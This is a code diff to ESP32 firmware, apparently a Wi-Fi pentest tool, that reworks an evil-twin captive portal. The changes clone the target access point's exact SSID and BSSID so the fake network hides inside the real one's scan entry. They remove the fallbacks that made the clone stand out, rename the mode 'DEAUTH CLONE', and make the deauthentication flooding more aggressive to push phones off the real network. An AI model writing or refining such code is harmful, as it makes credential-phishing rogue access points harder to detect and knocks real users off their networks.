@@ -454,12 +454,12 @@ bool rawTx(const uint8_t *f, int len) {
   bool apFirst = (wm == WIFI_MODE_AP || wm == WIFI_MODE_APSTA);
 
   auto tryTx = [&](wifi_interface_t ifx) -> bool {
-    esp_err_t err = esp_wifi_80211_tx(ifx, f, len, false);
+    esp_err_t err = esp_wifi_80211_tx(ifx, f, len, true);
     // The driver returns ESP_ERR_NO_MEM when its small static TX pool is
     // full. Bruce retries instead of dropping the frame; do the same.
     for (uint8_t i = 0; err == ESP_ERR_NO_MEM && i < 8; i++) {
       delay(1);
-      err = esp_wifi_80211_tx(ifx, f, len, false);
+      err = esp_wifi_80211_tx(ifx, f, len, true);
     }
     if (err == ESP_OK) gTxOk++; else gTxFail++;
     return err == ESP_OK;
@@ -1781,7 +1781,7 @@ void portalTest(UI &ui) {
 
   static const char *modes[] = {
       "CAPTIVE CLONE",
-      "TWIN BROADCAST",
+      "DEAUTH CLONE",
       "NEW SSID + PAGE",
   };
   int mode = ui.menu("PORTAL MODE", modes, 3, true);
@@ -1874,41 +1874,13 @@ void portalTest(UI &ui) {
   bool cloneBssid = false;
   bool hideClone = false;
   bool bssidFail = false;
-  if (mode != 2) {
-    static const char *twinNames[] = {"SAME NAME", "INVISIBLE", "GUEST SUFFIX",
-                                      "CLONE BSSID"};
-    int twin = ui.menu("TWIN SSID", twinNames, 4, true);
-    if (twin < 0) {
-      WiFi.mode(WIFI_OFF);
-      return;
-    }
-    if (twin == 3) {
-      size_t n = utf8Trim(apSsid.c_str(), 32);
-      apSsid = apSsid.substring(0, n);
-      shownSsid = apSsid;
-      cloneBssid = true;
-    } else if (twin == 1) {
-      // Hidden AP: the name is not broadcast, yet a phone with the profile
-      // still joins it. The name must stay exact - a hidden network with a
-      // suffix is a different profile and never matches.
-      size_t n = utf8Trim(apSsid.c_str(), 32);
-      apSsid = apSsid.substring(0, n);
-      shownSsid = apSsid;
-      hideClone = true;
-    } else if (twin == 0) {
-      // Separate BSSID plus a trailing space: a distinct profile for phones
-      // that have the real WPA2 network saved, so the open clone can actually
-      // be joined instead of fighting the saved key. Same visible name.
-      size_t n = utf8Trim(apSsid.c_str(), 30);
-      apSsid = apSsid.substring(0, n);
-      shownSsid = apSsid;
-      apSsid += " ";
-    } else {
-      size_t n = utf8Trim(apSsid.c_str(), 26);
-      apSsid = apSsid.substring(0, n);
-      apSsid += "_Guest";
-      shownSsid = apSsid;
-    }
+  // Full clone: exact SSID + exact BSSID, so phones fold the clone and the
+  // real AP into one scan entry instead of listing a second network.
+  if (mode != 2 && haveTarget) {
+    size_t n = utf8Trim(apSsid.c_str(), 32);
+    apSsid = apSsid.substring(0, n);
+    shownSsid = apSsid;
+    cloneBssid = true;
   }
   String apPass;
   if (mode != 2 && haveTarget) {
@@ -1946,38 +1918,29 @@ void portalTest(UI &ui) {
   // Bruce runs the portal as a plain AP even while it injects. Raw frames go
   // out through WIFI_IF_AP, and the AP is already pinned to the target
   // channel, so there is no STA interface to fight the AP for the radio.
-  // Clone the target's BSSID while the radio is OFF: IDF refuses
-  // esp_wifi_set_mac() on a running interface, and that refusal was why the
-  // clone kept landing on its own MAC (and taking the "_" fallback name).
+  // set_mac needs an initialised, stopped driver: calling it while
+  // WiFi.mode(WIFI_OFF) returns ESP_ERR_WIFI_NOT_INIT (12289). Start AP,
+  // stop, write the MAC, restart, verify. Hardware-tested sequence.
   if (cloneBssid) {
-    uint8_t m[6];
+    uint8_t m[6], cur[6] = {0};
     memcpy(m, target.bssid, 6);
-    esp_err_t e = esp_wifi_set_mac(WIFI_IF_AP, m);
-    if (e != ESP_OK) {
-      esp_wifi_stop();
-      delay(80);
-      e = esp_wifi_set_mac(WIFI_IF_AP, m);
-      Serial.printf("[PORTAL] clone bssid set err=%d\n", (int)e);
-    }
     WiFi.mode(WIFI_AP);
     delay(40);
-    uint8_t cur[6] = {0};
     esp_wifi_get_mac(WIFI_IF_AP, cur);
     if (memcmp(cur, m, 6) != 0) {
       esp_wifi_stop();
       delay(80);
-      esp_wifi_set_mac(WIFI_IF_AP, m);
+      esp_err_t e = esp_wifi_set_mac(WIFI_IF_AP, m);
       esp_wifi_start();
       delay(80);
       esp_wifi_get_mac(WIFI_IF_AP, cur);
+      Serial.printf("[PORTAL] clone bssid set err=%d\n", (int)e);
     }
     bssidFail = (memcmp(cur, m, 6) != 0);
     if (bssidFail) {
-      size_t z = utf8Trim(apSsid.c_str(), 31);
-      apSsid = apSsid.substring(0, z);
-      apSsid += "_";
-      shownSsid = apSsid;
-      Serial.println("[PORTAL] bssid refused - falling back to suffixed SSID");
+      // Keep the SSID exact even if the MAC is refused; a suffix would make
+      // the clone stand out as a second network in the scan list.
+      Serial.println("[PORTAL] bssid refused - keeping exact SSID");
     }
     Serial.printf("[PORTAL] clone bssid now %02X:%02X:%02X:%02X:%02X:%02X\n",
                   cur[0], cur[1], cur[2], cur[3], cur[4], cur[5]);
@@ -2280,7 +2243,7 @@ void portalTest(UI &ui) {
     setProbeLearning(false);
   }
   uint16_t seq = 0;
-  uint32_t pauseUntil = millis() + 8000;
+  uint32_t pauseUntil = millis() + 1500;
   uint32_t lastJoinMs = 0;
   int joinFlaps = 0;
   int prevJoined = 0;
@@ -2293,7 +2256,7 @@ void portalTest(UI &ui) {
   int lastHits = -1;
   uint32_t lastDraw = 0;
   const char *modeName =
-      mode == 0 ? "CAPTIVE CLONE" : (mode == 1 ? "TWIN BCAST" : "NEW SSID");
+      mode == 0 ? "CAPTIVE CLONE" : (mode == 1 ? "DEAUTH CLONE" : "NEW SSID");
 
   while (digitalRead(0) == HIGH) {
     if (ui.backTapped()) break;
@@ -2305,10 +2268,12 @@ void portalTest(UI &ui) {
     dns.processNextRequest();
     server.handleClient();
 
-    // Poll associations quickly: a 500 ms gap meant half a second of our own
-    // deauth chasing the phone off the clone right after it associated.
+    // Portal-safe deauth. While the clone has zero clients, kick phones off
+    // the real AP: unicast to learned clients, broadcast only as fallback.
+    // Once a phone is ON the clone, never broadcast (same BSSID would kick
+    // our own guest) - only unicast to clients still on the real AP.
     if (doDeauth) {
-      if (hits != lastHits) pauseUntil = millis() + 7000;
+      if (hits != lastHits) pauseUntil = millis() + 6000;
       if (millis() - lastPoll >= 120) {
         lastPoll = millis();
         wifi_sta_list_t staList;
@@ -2319,24 +2284,18 @@ void portalTest(UI &ui) {
         }
         if (gAssocPending) {
           gAssocPending = false;
-          pauseUntil = millis() + 1800;
+          pauseUntil = millis() + 2500;
         }
-        if (joined > 0) zeroPolls = 0;
-        else if (millis() - lastZero >= 400) {
+        if (joined > 0) {
+          zeroPolls = 0;
+          if (prevJoined == 0 && (int32_t)(millis() - pauseUntil) >= 0)
+            pauseUntil = millis() + 3000;
+        } else if (millis() - lastZero >= 400) {
           lastZero = millis();
           if (zeroPolls < 4) zeroPolls++;
         }
+        prevJoined = joined;
       }
-      if (joined > 0) pauseUntil = millis() + 5000;
-      if (joined > 0 && prevJoined == 0) lastJoinMs = millis();
-      if (joined == 0 && prevJoined > 0 && millis() - lastJoinMs < 4000) {
-        if (++joinFlaps >= 3) {
-          pauseUntil = millis() + 30000;
-          Serial.println("[PORTAL] join flapping - kicks paused 30s");
-          joinFlaps = 0;
-        }
-      }
-      prevJoined = joined;
       kickQuiet = ((int32_t)(millis() - pauseUntil) < 0);
     }
 
@@ -2354,27 +2313,24 @@ void portalTest(UI &ui) {
           rawTx(f, sizeof(f));
         }
       };
-      if (mode == 1) {
-        if (millis() - lastBcast >= 150) {
+      if (joined == 0) {
+        uint32_t gap = (mode == 1) ? 160 : 220;
+        if (millis() - lastBcast >= gap) {
           lastBcast = millis();
-          burst(3);
+          int kicked = kickLearned(seq, target.bssid, 8);
+          if (kicked == 0) burst(mode == 1 ? 4 : 2);
         }
-      } else if (joined == 0 && zeroPolls >= 3 &&
-                 millis() - lastBcast >= 450) {
+      } else if (millis() - lastBcast >= 240) {
         lastBcast = millis();
-        if (kickLearned(seq, target.bssid, 8) == 0) burst(2);
+        kickLearned(seq, target.bssid, 6);
       }
-      if (gAssocPending || joined > 0) {
-        pauseUntil = millis() + (gAssocPending ? 2500 : 5000);
-        gAssocPending = false;
-      } else {
-        wifi_sta_list_t now;
-        memset(&now, 0, sizeof(now));
-        if (esp_wifi_ap_get_sta_list(&now) == ESP_OK && now.num > 0) {
-          joined = now.num;
-          cacheJoined(now);
-          pauseUntil = millis() + 5000;
-        }
+      wifi_sta_list_t now;
+      memset(&now, 0, sizeof(now));
+      if (esp_wifi_ap_get_sta_list(&now) == ESP_OK && now.num > 0) {
+        if (joined == 0) pauseUntil = millis() + 3000;
+        joined = now.num;
+        cacheJoined(now);
+        prevJoined = joined;
       }
     }
 
@@ -2432,7 +2388,7 @@ void portalTest(UI &ui) {
       }
       if (bssidFail) {
         char wb[32];
-        ui.textFit("CLONE FAILED - SUFFIXED", wb, sizeof(wb), 150, 1);
+        ui.textFit("CLONE FAILED - MAC", wb, sizeof(wb), 150, 1);
         t.setTextColor(C_BAD, C_BG);
         t.drawString(wb, 12, 172, 1);
       }
